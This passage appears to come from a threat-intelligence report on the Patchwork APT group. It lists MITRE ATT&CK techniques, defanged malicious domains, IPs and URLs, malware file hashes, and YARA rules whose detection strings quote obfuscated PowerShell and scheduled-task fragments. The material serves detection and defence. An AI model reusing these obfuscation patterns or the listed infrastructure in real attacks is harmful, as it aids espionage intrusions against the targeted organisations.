+<td class="k2-body3" dir="auto">Resource Development</td>
+<td class="k2-body3" dir="auto">TA0042</td>
+<td class="k2-body3" dir="auto">T1608.005</td>
+<td class="k2-body3" dir="auto">Stage Capabilities: Link Target</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Initial Access</td>
+<td class="k2-body3" dir="auto">TA0001</td>
+<td class="k2-body3" dir="auto">T1190</td>
+<td class="k2-body3" dir="auto">Exploit Public-Facing Application</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Initial Access</td>
+<td class="k2-body3" dir="auto">TA0001</td>
+<td class="k2-body3" dir="auto">T1566.001</td>
+<td class="k2-body3" dir="auto">Phishing: Spearphishing Attachment</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Initial Access</td>
+<td class="k2-body3" dir="auto">TA0001</td>
+<td class="k2-body3" dir="auto">T1566.002</td>
+<td class="k2-body3" dir="auto">Phishing: Spearphishing Link</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Execution</td>
+<td class="k2-body3" dir="auto">TA0002</td>
+<td class="k2-body3" dir="auto">T1047</td>
+<td class="k2-body3" dir="auto">Windows Management Instrumentation</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Execution</td>
+<td class="k2-body3" dir="auto">TA0002</td>
+<td class="k2-body3" dir="auto">T1059.001</td>
+<td class="k2-body3" dir="auto">Command and Scripting Interpreter: PowerShell</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Execution</td>
+<td class="k2-body3" dir="auto">TA0002</td>
+<td class="k2-body3" dir="auto">T1059.003</td>
+<td class="k2-body3" dir="auto">Command and Scripting Interpreter: Windows Command Shell</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Execution</td>
+<td class="k2-body3" dir="auto">TA0002</td>
+<td class="k2-body3" dir="auto">T1204.001</td>
+<td class="k2-body3" dir="auto">User Execution: Malicious Link</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Execution</td>
+<td class="k2-body3" dir="auto">TA0002</td>
+<td class="k2-body3" dir="auto">T1204.002</td>
+<td class="k2-body3" dir="auto">User Execution: Malicious File</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Persistence</td>
+<td class="k2-body3" dir="auto">TA0003</td>
+<td class="k2-body3" dir="auto">T1053.005</td>
+<td class="k2-body3" dir="auto">Scheduled Task/Job: Scheduled Task</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Persistence</td>
+<td class="k2-body3" dir="auto">TA0003</td>
+<td class="k2-body3" dir="auto">T1136.001</td>
+<td class="k2-body3" dir="auto">Create Account: Local Account</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Persistence</td>
+<td class="k2-body3" dir="auto">TA0003</td>
+<td class="k2-body3" dir="auto">T1505.003</td>
+<td class="k2-body3" dir="auto">Server Software Component: Web Shell</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Stealth</td>
+<td class="k2-body3" dir="auto">TA0005</td>
+<td class="k2-body3" dir="auto">T1027.003</td>
+<td class="k2-body3" dir="auto">Obfuscated Files or Information: Steganography</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Stealth</td>
+<td class="k2-body3" dir="auto">TA0005</td>
+<td class="k2-body3" dir="auto">T1027.010</td>
+<td class="k2-body3" dir="auto">Obfuscated Files or Information: Command Obfuscation</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Stealth</td>
+<td class="k2-body3" dir="auto">TA0005</td>
+<td class="k2-body3" dir="auto">T1027.013</td>
+<td class="k2-body3" dir="auto">Obfuscated Files or Information: Encrypted/Encoded File</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Stealth</td>
+<td class="k2-body3" dir="auto">TA0005</td>
+<td class="k2-body3" dir="auto">T1036.004</td>
+<td class="k2-body3" dir="auto">Masquerading: Masquerade Task or Service</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Stealth</td>
+<td class="k2-body3" dir="auto">TA0005</td>
+<td class="k2-body3" dir="auto">T1036.005</td>
+<td class="k2-body3" dir="auto">Masquerading: Match Legitimate Resource Name or Location</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Stealth</td>
+<td class="k2-body3" dir="auto">TA0005</td>
+<td class="k2-body3" dir="auto">T1070.004</td>
+<td class="k2-body3" dir="auto">Indicator Removal: File Deletion</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Stealth</td>
+<td class="k2-body3" dir="auto">TA0005</td>
+<td class="k2-body3" dir="auto">T1140</td>
+<td class="k2-body3" dir="auto">Deobfuscate/Decode Files or Information</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Stealth</td>
+<td class="k2-body3" dir="auto">TA0005</td>
+<td class="k2-body3" dir="auto">T1202</td>
+<td class="k2-body3" dir="auto">Indirect Command Execution</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Stealth</td>
+<td class="k2-body3" dir="auto">TA0005</td>
+<td class="k2-body3" dir="auto">T1216</td>
+<td class="k2-body3" dir="auto">System Script Proxy Execution</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Stealth</td>
+<td class="k2-body3" dir="auto">TA0005</td>
+<td class="k2-body3" dir="auto">T1564.003</td>
+<td class="k2-body3" dir="auto">Hide Artifacts: Hidden Window</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Stealth</td>
+<td class="k2-body3" dir="auto">TA0005</td>
+<td class="k2-body3" dir="auto">T1574.001</td>
+<td class="k2-body3" dir="auto">Hijack Execution Flow: DLL</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Stealth</td>
+<td class="k2-body3" dir="auto">TA0005</td>
+<td class="k2-body3" dir="auto">T1620</td>
+<td class="k2-body3" dir="auto">Reflective Code Loading</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Defense Impairment</td>
+<td class="k2-body3" dir="auto">TA0112</td>
+<td class="k2-body3" dir="auto">T1112</td>
+<td class="k2-body3" dir="auto">Modify Registry</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Defense Impairment</td>
+<td class="k2-body3" dir="auto">TA0112</td>
+<td class="k2-body3" dir="auto">T1553.004</td>
+<td class="k2-body3" dir="auto">Subvert Trust Controls: Install Root Certificate</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Credential Access</td>
+<td class="k2-body3" dir="auto">TA0006</td>
+<td class="k2-body3" dir="auto">T1110.001</td>
+<td class="k2-body3" dir="auto">Brute Force: Password Guessing</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Credential Access</td>
+<td class="k2-body3" dir="auto">TA0006</td>
+<td class="k2-body3" dir="auto">T1110.003</td>
+<td class="k2-body3" dir="auto">Brute Force: Password Spraying</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Credential Access</td>
+<td class="k2-body3" dir="auto">TA0006</td>
+<td class="k2-body3" dir="auto">T1110.004</td>
+<td class="k2-body3" dir="auto">Brute Force: Credential Stuffing</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Credential Access</td>
+<td class="k2-body3" dir="auto">TA0006</td>
+<td class="k2-body3" dir="auto">T1552.001</td>
+<td class="k2-body3" dir="auto">Unsecured Credentials: Credentials In Files</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Credential Access</td>
+<td class="k2-body3" dir="auto">TA0006</td>
+<td class="k2-body3" dir="auto">T1557</td>
+<td class="k2-body3" dir="auto">Adversary-in-the-Middle</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Discovery</td>
+<td class="k2-body3" dir="auto">TA0007</td>
+<td class="k2-body3" dir="auto">T1082</td>
+<td class="k2-body3" dir="auto">System Information Discovery</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Discovery</td>
+<td class="k2-body3" dir="auto">TA0007</td>
+<td class="k2-body3" dir="auto">T1518</td>
+<td class="k2-body3" dir="auto">Software Discovery</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Discovery</td>
+<td class="k2-body3" dir="auto">TA0007</td>
+<td class="k2-body3" dir="auto">T1614</td>
+<td class="k2-body3" dir="auto">System Location Discovery</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Lateral Movement</td>
+<td class="k2-body3" dir="auto">TA0008</td>
+<td class="k2-body3" dir="auto">T1550.004</td>
+<td class="k2-body3" dir="auto">Use Alternate Authentication Material: Web Session Cookie</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Command and Control</td>
+<td class="k2-body3" dir="auto">TA0011</td>
+<td class="k2-body3" dir="auto">T1071.001</td>
+<td class="k2-body3" dir="auto">Application Layer Protocol: Web Protocols</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Command and Control</td>
+<td class="k2-body3" dir="auto">TA0011</td>
+<td class="k2-body3" dir="auto">T1090</td>
+<td class="k2-body3" dir="auto">Proxy</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Command and Control</td>
+<td class="k2-body3" dir="auto">TA0011</td>
+<td class="k2-body3" dir="auto">T1105</td>
+<td class="k2-body3" dir="auto">Ingress Tool Transfer</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Command and Control</td>
+<td class="k2-body3" dir="auto">TA0011</td>
+<td class="k2-body3" dir="auto">T1665</td>
+<td class="k2-body3" dir="auto">Hide Infrastructure</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Exfiltration</td>
+<td class="k2-body3" dir="auto">TA0010</td>
+<td class="k2-body3" dir="auto">T1048.003</td>
+<td class="k2-body3" dir="auto">Exfiltration Over Alternative Protocol: Exfiltration Over Unencrypted Non-C2 Protocol</td>
+</tr>
+</tbody>
+</table>
+</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">Indicators of Compromise (IOCs)</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2"><i>Note: Some of the domains listed below imitate the names of legitimate organizations. These organizations are not affiliated with the malicious activity described in this research.</i></p>
+</div>
+</div>
+<h3 class="article-subheading article-subheading--accent k2-title-h5">Domains</h3>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><ul>
+<li>arrayhouse[.]org</li>
+<li>asfpk[.]org</li>
+<li>asiannetmark[.]org</li>
+<li>avic-cn[.]com</li>
+<li>baykartach[.]com</li>
+<li>birdlogo[.]org</li>
+<li>boxmoto[.]org</li>
+<li>cas-edu[.]org</li>
+<li>chinagreenenergy[.]org</li>
+<li>classicsedge[.]org</li>
+<li>conteck[.]org</li>
+<li>coolight[.]org</li>
+<li>cslandpro[.]org</li>
+<li>digitalresearchlab[.]org</li>
+<li>fia[.]gov-pksupport[.]org</li>
+<li>futuregreenpower[.]org</li>
+<li>fysat[.]org</li>
+<li>gcl-power-cn[.]org</li>
+<li>gcl-power[.]org</li>
+<li>gclsi-powers[.]org</li>
+<li>gemch-cn[.]org</li>
+<li>gov-pksupport[.]org</li>
+<li>graypark[.]org</li>
+<li>hituniversities[.]org</li>
+<li>javacare[.]org</li>
+<li>lkcert[.]org</li>
+<li>lvksecurity[.]org</li>
+<li>mail[.]baykartach[.]com</li>
+<li>mail[.]gov-pksupport[.]org</li>
+<li>metaslate[.]org</li>
+<li>mewch[.]org</li>
+<li>muddtech[.]org</li>
+<li>n3rcgovpk[.]org</li>
+<li>navalinfo[.]org</li>
+<li>ncciapk[.]org</li>
+<li>nr3c[.]gov-pksupport[.]org</li>
+<li>pakcop[.]org</li>
+<li>pakdigital[.]org</li>
+<li>pakfileserver[.]org</li>
+<li>pakistanpower[.]org</li>
+<li>pakonline[.]org</li>
+<li>pakpower[.]live</li>
+<li>paksecure[.]org</li>
+<li>paksecurity[.]org</li>
+<li>peeca[.]site</li>
+<li>pieas[.]gov-pksupport[.]org</li>
+<li>pksecure[.]org</li>
+<li>powerpk[.]org</li>
+<li>psca-gop[.]org</li>
+<li>qavonix[.]org</li>
+<li>satdevinfo[.]org</li>
+<li>seainfoweb[.]org</li>
+<li>secscience[.]org</li>
+<li>semidetab[.]org</li>
+<li>suparco[.]gov-pksupport[.]org</li>
+<li>techmomentum[.]org</li>
+<li>technomod[.]org</li>
+<li>techoption[.]org</li>
+<li>tickimmazy[.]org</li>
+<li>webmajic[.]org</li>
+<li>webrobt[.]org</li>
+<li>webzcraft[.]org</li>
+<li>wtechnote[.]org</li>
+<li>zartmedia[.]org</li>
+<li>zonawood[.]org</li>
+</ul>
+</div>
+</div>
+<h3 class="article-subheading article-subheading--accent k2-title-h5">IP Addresses</h3>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><ul>
+<li>158.62.198[.]68</li>
+<li>162.216.241[.]163</li>
+<li>162.252.173[.]88</li>
+<li>178.83.121[.]208</li>
+<li>185.233.166[.]207</li>
+<li>193.226.78[.]46</li>
+<li>200.102.179[.]152</li>
+<li>205.234.170[.]30</li>
+<li>205.234.170[.]213</li>
+<li>213.145.86[.]206</li>
+</ul>
+</div>
+</div>
+<h3 class="article-subheading article-subheading--accent k2-title-h5">URLs</h3>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><ul>
+<li>hxxps://pakonline[.]org/download/fetch/list1/34687/view/4a2f7cef-68b1-4f84-936c-b64d265f8e8a</li>
+<li>hxxps://fysat[.]org/m4/29/51f8ff3c-ddd1-4dc5-babb-499ed9669329</li>
+<li>hxxps://webrobt[.]org/5858/c060cd29-0709-4fa8-a191-e8f9aeb035e5</li>
+<li>hxxps://pakcop[.]org/download/fetch/list1/22751/view/0c92310a-d9ae-4fea-8906-8b8760c9a596</li>
+<li>hxxps://navalinfo[.]org/c1/512deef6-48c2-478c-8a3d-8fca604889f9</li>
+<li>hxxps://lvksecurity[.]org/c5/14cd6232-d786-424d-99fe-c7a4fd4df4a8</li>
+<li>hxxps://pksecure[.]org/download/fetch/list1/28453/view/a4dbc783-1370-45c4-a986-025bd1e0a0b2</li>
+<li>hxxps://pksecure[.]org/download/fetch/list1/27322/view/ddf1d0a0-8508-492b-a8d7-ab7f0cb1be86</li>
+<li>hxxps://cas-edu[.]org/download/fetch/list6/33915/view/82237588-a441-4bf9-8f54-17323cda9dbc</li>
+<li>hxxps://paksecurity[.]org/h/rZ</li>
+<li>hxxps://peeca[.]site/6/RO</li>
+<li>hxxps://wtechnote[.]org/c019e2b6b055-48d2/a5c5a153b6caddd7.php</li>
+<li>hxxps://techoption[.]org/tHjFCiMNw5Bs/H7OG7pFMzFh5.php</li>
+<li>hxxps://secscience[.]org/sXwc0Gznwd3F/C3gwzSFOY0YX.php</li>
+<li>hxxps://graypark[.]org/sXwc0Gznwd3F/C3gwzSFOY0YX.php</li>
+<li>hxxps://metaslate[.]org/uBF7J3Oasiut/pE7rAq5Rz02L.php</li>
+<li>hxxps://techmomentum[.]org/SqX55Z32TtCh/oA3gW185qmtI.php</li>
+<li>hxxps://webmajic[.]org/A2Di9b0OMuxQ/fh4rfnHdEOr4.php</li>
+</ul>
+</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">File Hashes</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="article-table article-table--scroll">
+<div class="article-table__scroller">
+<table class="article-table__table">
+<thead>
+<tr>
+<th class="k2-subtitle3" dir="auto">Hash Type</th>
+<th class="k2-subtitle3" dir="auto">Hash</th>
+<th class="k2-subtitle3" dir="auto">Observed Filename</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">69d8241d3539fa4b711117efa808ebb500ade31b</td>
+<td class="k2-body3" dir="auto">stage2.dll</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">874976e94f1b84962b17af984e7068b764a21bbc</td>
+<td class="k2-body3" dir="auto">cef_frame.dll</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">2d060b0cb526c8745df9b68fe99efd100bc70e9f</td>
+<td class="k2-body3" dir="auto">AIRMed26.lnk</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">15db0b668cb3b080c47be1a7777571676d4d8ab4</td>
+<td class="k2-body3" dir="auto">Suspention.lnk</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">3d7b9ae795e3b22c0f3ff3fbb8751caec28d3a28</td>
+<td class="k2-body3" dir="auto">cef_frame.dll</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">6678e9c0986a7fcc75063c78e143bf14e42c6286</td>
+<td class="k2-body3" dir="auto">P26SPF211985.lnk</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">94e4d789833fcc837670840ac24bee6d52dd781c</td>
+<td class="k2-body3" dir="auto">jli.dll</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">84e787d896c0bd00ad0650abd191d561c4f4ce51</td>
+<td class="k2-body3" dir="auto">stb7cn3q.exe</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">1d49b4df1ac6ef65dffc2e0eddeabb5b80bf707f</td>
+<td class="k2-body3" dir="auto">tdc4ro4c1.exe</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">b776f4ec12ee31fd117f01b7edd85d993c347fa9</td>
+<td class="k2-body3" dir="auto">Bank_Requisition.lnk</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">18ca5823ac1b7b44757a37400105f1ef55235018</td>
+<td class="k2-body3" dir="auto">cef_frame.dll</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">acdf6fa6ebcb80beb8039eb849cb473d00f1e56d</td>
+<td class="k2-body3" dir="auto">FAKE_CAPTCHA.lnk</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">83f411afe3581f38358d5a2b0271b4499459f8e4</td>
+<td class="k2-body3" dir="auto">84578.lnk</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">69427ee81435789bd3ae43e145d92a0dd8c04adb</td>
+<td class="k2-body3" dir="auto">Advisory_2026.rar</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">241cd58e0585aa96280c88a0a9ce3d642e750481</td>
+<td class="k2-body3" dir="auto">ZONG.lnk</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">35d596a1486b33f696731b41471b87d9db966724</td>
+<td class="k2-body3" dir="auto">zong.rar</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">cb785aeab82bb7c975e26b761c327ca03709e995</td>
+<td class="k2-body3" dir="auto">libcef.dll</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">d4e28b88a619e8f7fa3a4723884db54dca304a27</td>
+<td class="k2-body3" dir="auto">ICASSE2026.lnk</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">46cf5f300a695122cd8eec090fcfa079aacd2ec8</td>
+<td class="k2-body3" dir="auto">Protego.exe</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">a6572a4da64e26325f360a6b0d6d6aa6d6f6474c</td>
+<td class="k2-body3" dir="auto">msdtctm.dll</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">3614f3f10b5b05c8f06953ef21bb8f36a64b8da9</td>
+<td class="k2-body3" dir="auto">SystemSettings.dll</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">b1e2414e36782fd49fd8cbc6524bdee8f0e4c907</td>
+<td class="k2-body3" dir="auto">24857.exe</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">fd4133763a260306a1f07828d4c2dbf183d0cb3e</td>
+<td class="k2-body3" dir="auto">3viy06pm.exe</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">02ddad8322c70ade926b6d80172135de64e4c01b</td>
+<td class="k2-body3" dir="auto">libvlc.dzlzlz</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">f751bf34c00123759f7435d1ecdf7c247f5a90f1</td>
+<td class="k2-body3" dir="auto">ohlcjxml.exe</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">5cf716dc70a0de1656b933c5ac2b1b56bae29f7f</td>
+<td class="k2-body3" dir="auto">Report_2026.lnk</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">b689b848321247d6b395d6710dd25c8344e2b38a</td>
+<td class="k2-body3" dir="auto">SystemSettings.dll</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">c5d710c493b149ce3a923c696c4b8d8a76e46c2a</td>
+<td class="k2-body3" dir="auto">klwhwpng4.exe</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">08a14fd3331ba50be7ff8f08f58ddc14247bd32d</td>
+<td class="k2-body3" dir="auto">b1yr629n.exe</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">e78282612070cd5e9a196ae618ea39cff0981adb</td>
+<td class="k2-body3" dir="auto">SAMLIB.dll</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">47d89722d4b0af1ed8017d85966ec4912ab420ae</td>
+<td class="k2-body3" dir="auto">Application_Form.lnk</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">db82d7c9d3c33ff0e074ff2b3a7809b3d80f3047</td>
+<td class="k2-body3" dir="auto">xzn7v8.exe</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">da985b827c9555d8bb177f74617757b2209b3a99</td>
+<td class="k2-body3" dir="auto">2bqr1sz.exe</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">6f2aa2fb7f56280443a31e88fb6609a5bee2ea0c</td>
+<td class="k2-body3" dir="auto">PICT.lnk</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">5d97d28e274551cec25e6292847336fa01c172d8</td>
+<td class="k2-body3" dir="auto">SAMLIB.dll</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SHA1</td>
+<td class="k2-body3" dir="auto">eb05da71eeeeb029106a19bd589f947ba7707e70</td>
+<td class="k2-body3" dir="auto">PICT.rar</td>
+</tr>
+</tbody>
+</table>
+</div>
+</div>
+<h4 class="article-subheading article-subheading--accent k2-title-h5">YARA Rules</h4>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><pre>rule win_loader_patchwork_cef_frame {
+  meta:
+    author = "Group-IB Threat Intelligence"
+    company = "Group-IB"
+    date = "2026-11-30"
+    description = "Detects Patchwork cef_frame.dll loader that decrypts an embedded implant with AES through Windows CryptoAPI"
+    sample = "2e96a97fe4567644496707b21e8f56dab4d73ce2c233ae468dc9e51bb6bd7225"
+
+  strings:
+    $s1 = "loader.dll"
+    $s2 = "loader.cpp"
+    $s3 = "TbsAppInstance"
+    $s4 = "GetObjectLog"
+    $s5 = "CryptDecrypt"
+    $s6 = "CryptImportKey"
+
+  condition:
+    uint16(0) == 0x5A4D and filesize &lt; 5MB and $s3 and 3 of ($s*)
+}
+</pre>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><pre>rule win_loader_patchwork_libcef {
+  meta:
+    author = "Group-IB Threat Intelligence"
+    company = "Group-IB"
+    date = "2026-11-30"
+    description = "Detects Patchwork fake libcef.dll loader that decodes its implant from data appended to Nvidia.png"
+    sample = "9e97ed6a733f9592bbd3d27af754967dd2c421b0ea4d0a17c0134e21e545f656"
+
+  strings:
+    $s1 = "C:\\Windows\\Tasks\\Nvidia.png" wide ascii
+    $s2 = "N1D1A#2026C3FXVK" wide ascii
+    $s3 = "cef_string_utf8_to_utf16"
+
+  condition:
+    uint16(0) == 0x5A4D and filesize &lt; 20MB and ($s2 or ($s1 and $s3))
+}
+</pre>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><pre>rule win_trojan_patchwork_implant {
+  meta:
+    author = "Group-IB Threat Intelligence"
+    company = "Group-IB"
+    date = "2026-11-30"
+    description = "Detects the Patchwork in-memory implant (x86 and x64) by its beacon format strings and anti-analysis checks. The anti-analysis strings are shared with the 2026 builds of the group's .NET backdoor, so those may match as well"
+    sample = "5dc55f319326417ef66a69045feee207a062b4120a74877e3f4f30eaf61ae5cf"
+
+  strings:
+    $b1 = "%s=%s$!!$%s$!!$%s$!!$%s$!!$%s$!!$%s$!!$"
+    $b2 = "%s=33up$!!$%s$!!$%s"
+    $b3 = "%s=uep$@$%s$@$%s"
+    $b4 = "%s=error@$$@%s@$$@%s"
+    $b5 = "%s=%s!$$$!%s!$$$!%s"
+    $a1 = "A.N.T.I.O.F"
+    $a2 = "C:\\sandbox\\"
+    $a3 = "Reverse DNS for %s: %s"
+
+  condition:
+    2 of ($b*) or (1 of ($b*) and 2 of ($a*))
+}
+</pre>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><pre>rule lnk_downloader_patchwork_powershell {
+  meta:
+    author = "Group-IB Threat Intelligence"
+    company = "Group-IB"
+    date = "2026-11-30"
+    description = "Detects a Patchwork LNK file that runs an obfuscated PowerShell command with cmdlets split by empty quotes"
+    sample = "be0a57397f20f03e642357dbb33ed0455d18cd999e94f8547bc3202e3d73d3ac"
+
+  strings:
+    $s1 = "iw''r" wide ascii
+    $s2 = "s''ap''s" wide ascii
+    $s3 = "r''en" wide ascii
+    $s4 = "c''p''i" wide ascii
+    $s5 = "(g''cm sch*)" wide ascii
+    $s6 = "/c''r''e''a''te" wide ascii
+
+  condition:
+    uint32(0) == 0x0000004C and filesize &lt; 100KB and 3 of ($s*)
+}
+</pre>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><pre>rule win_downloader_patchwork_scrambled_extensions {
+  meta:
+    author = "Group-IB Threat Intelligence"
+    company = "Group-IB"
+    date = "2026-11-30"
+    description = "Detects the Patchwork launcher variant that locates PowerShell through a wildcard and downloads files with padded extensions"
+
+  strings:
+    $s1 = "where p*s*ll.?x?" wide ascii nocase
+    $s2 = ".ezxzez" wide ascii
+    $s3 = ".dylyly" wide ascii
+    $s4 = ".dzlzlz" wide ascii
+    $s5 = "-replace 'z',''" wide ascii
+    $s6 = "-replace 'y',''" wide ascii
+
+  condition:
+    uint32(0) == 0x0000004C and filesize &lt; 100KB and $s1 and 2 of ($s2, $s3, $s4, $s5, $s6)
+}
+</pre>
+</div>
+</div>
+</div>
+</div>
+</div>
+<aside class="c-16 c-md-5 offset-md-2 c-lg-5 offset-lg-2 c-xl-5 offset-xl-2 competitor-hub-article__sidebar">
+<div class="competitor-hub-article-sidebar">
+<div class="competitor-hub-article-sidebar__block competitor-hub-article-sidebar__authors">
+<div class="competitor-hub-article-sidebar__heading k2-title-h6">Authors</div>
+<div class="competitor-hub-article-sidebar__list">
+<a class="competitor-hub-article-sidebar__author" href="https://www.group-ib.com/author/faraz-ali/">
+
+<div class="competitor-hub-article-sidebar__author-about">
+<div class="competitor-hub-article-sidebar__author-name k2-subtitle2">Faraz Ali</div>
+<div class="competitor-hub-article-sidebar__author-position k2-body3">APT Analyst</div>
+</div>
+</a>
+<a class="competitor-hub-article-sidebar__author" href="https://www.group-ib.com/author/mansour-alhmoud/">
+
+<div class="competitor-hub-article-sidebar__author-about">
+<div class="competitor-hub-article-sidebar__author-name k2-subtitle2">Mansour Alhmoud</div>
+<div class="competitor-hub-article-sidebar__author-position k2-body3">APT Research Team Leader</div>
+</div>
+</a>
+</div>
+</div>
+<div class="competitor-hub-article-sidebar__block competitor-hub-article-sidebar__posts">
+<div class="competitor-hub-article-sidebar__heading k2-title-h6">Blog posts</div>
+<div class="competitor-hub-article-sidebar__list">
+<a class="competitor-hub-article-sidebar__post" href="https://www.group-ib.com/blog/cybersuperman-ai-agent/">
+
+<div class="competitor-hub-article-sidebar__post-about">
+<div class="competitor-hub-article-sidebar__post-date k2-caption">December 10</div>
+<div class="competitor-hub-article-sidebar__post-title k2-subtitle2">CyberSuperMan’s Intrusion: How an AI Agent Targeted Micro-Lending Platforms</div>
+</div>
+</a>
